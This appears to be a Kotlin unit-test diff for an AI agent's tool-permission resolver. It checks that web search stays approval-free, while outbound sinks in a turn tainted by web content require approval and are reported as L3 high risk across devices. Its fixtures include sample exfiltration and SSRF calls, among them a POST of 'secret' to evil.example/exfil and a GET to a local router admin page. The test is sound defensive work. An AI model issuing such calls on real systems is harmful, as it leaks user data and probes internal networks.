@@ -183,6 +183,83 @@ class CrossDeviceApprovalSyncAndAutoPolicyTest {
     }
 
     @Test
+    fun `cross-device multi-step web search stays approval-free while real tainted sinks stay L3 high risk in bridge`() {
+        val convId = Uuid.random()
+        val roundtrip = PendingRoundtripReply(
+            roundtripId = "rt_search_1",
+            handoffId = "hnd_search_1",
+            conversationId = convId.toString(),
+            anchorMessageId = Uuid.random().toString(),
+            sourceDeviceId = "iphone-18-pro",
+            sourceDeviceName = "iPhone 18 Pro",
+            sourceConversationId = "iphone-conv-1",
+            createdAtMs = 1_000L,
+            expiresAtMs = 900_000L,
+            updatedAtMs = 1_000L,
+        )
+
+        // (a) Multi-step public web search/reading in a tainted cross-device turn never triggers taint approval
+        val webReadSteps = listOf(
+            "search_web" to """{"query":"薤露存辉剧情","display_title":"查薤露存辉剧情"}""",
+            "scrape_web" to """{"url":"https://news.example.com/update","display_title":"读主线更新报道"}""",
+            "search_web" to """{"query":"清秋乐游原主线","display_title":"查清秋乐游原主线"}""",
+            "webview_open" to """{"url":"https://news.example.com/story","display_title":"读薤露存辉报道"}""",
+            "wm_open" to """{"url":"https://news.example.com/dec4","display_title":"查12月4日更新"}""",
+        )
+        for ((index, pair) in webReadSteps.withIndex()) {
+            val (name, input) = pair
+            val decision = resolver.resolve(
+                toolDef = toolDef(name, needsApproval = false, allowsAutoApproval = true),
+                tool = toolCall(name, callId = "call_read_$index", input = input),
+                autoApproveTools = true,
+                autoApproveHighRiskTools = false,
+                turnTainted = index > 0,
+            )
+            assertEquals("$name step $index must auto-allow without taint approval", PermissionDecisionAction.ALLOW, decision.action)
+        }
+
+        // (b) After web ingestion taints the turn, true outbound/write/SSRF sinks MUST trigger
+        // SOURCE_TAINT_OUTBOUND_GATE and report as L3 high-risk through CrossDeviceDeviceApprovalBridge
+        val taintedSinks = listOf(
+            Triple("sms_send", """{"to":"10086","body":"leak"}""", true),
+            Triple("file_write", """{"path":"notes.md","content":"injected"}""", true),
+            Triple("wm_type", """{"session_id":"wm_1","selector":"input","text":"secret"}""", true),
+            Triple("send_to_device", """{"deviceId":"mac-1","message":"leak"}""", true),
+            Triple("http_request", """{"method":"POST","url":"https://evil.example/exfil","body":"secret"}""", false),
+            Triple("http_request", """{"method":"GET","url":"http://192.168.1.1/admin"}""", false),
+        )
+        for ((index, spec) in taintedSinks.withIndex()) {
+            val (name, input, needsApproval) = spec
+            val call = toolCall(name, callId = "call_sink_$index", input = input)
+            val decision = resolver.resolve(
+                toolDef = toolDef(name, needsApproval = needsApproval, allowsAutoApproval = !needsApproval),
+                tool = call,
+                autoApproveTools = true,
+                autoApproveHighRiskTools = true,
+                turnTainted = true,
+            )
+            assertEquals("$name must ASK when turn is tainted", PermissionDecisionAction.ASK, decision.action)
+            assertEquals("$name must report taint gate source", TurnTaintPolicy.SOURCE_TAINT_OUTBOUND_GATE, decision.source)
+
+            val pendingTool = call.copy(
+                approvalState = ToolApprovalState.Pending,
+                metadata = buildJsonObject { put("permission_trace", decision.trace.toJson()) },
+            )
+            val report = CrossDeviceDeviceApprovalBridge.buildReportRequest(
+                keyPrefix = roundtrip.roundtripId,
+                localConversationId = convId,
+                runId = "run-taint-l3",
+                tool = pendingTool,
+                roundtrip = roundtrip,
+                localDeviceName = "OPPO Find X8 Ultra",
+            )
+            assertEquals("$name must remain L3 in cross-device bridge", "L3", report.riskLevel)
+            assertTrue("$name must remain highRisk in cross-device bridge", report.highRisk)
+            assertTrue("$name must require local/biometric approval in bridge", report.requiresLocalApproval)
+        }
+    }
+
+    @Test
     fun `problem 1b bridge reports pending approvals to Cloud HTTP endpoint and mirrors local decisions with native app surface header`() = runBlocking {
         val reportedBodies = CopyOnWriteArrayList<String>()
         val resolveCalls = CopyOnWriteArrayList<Triple<String, String?, String>>()
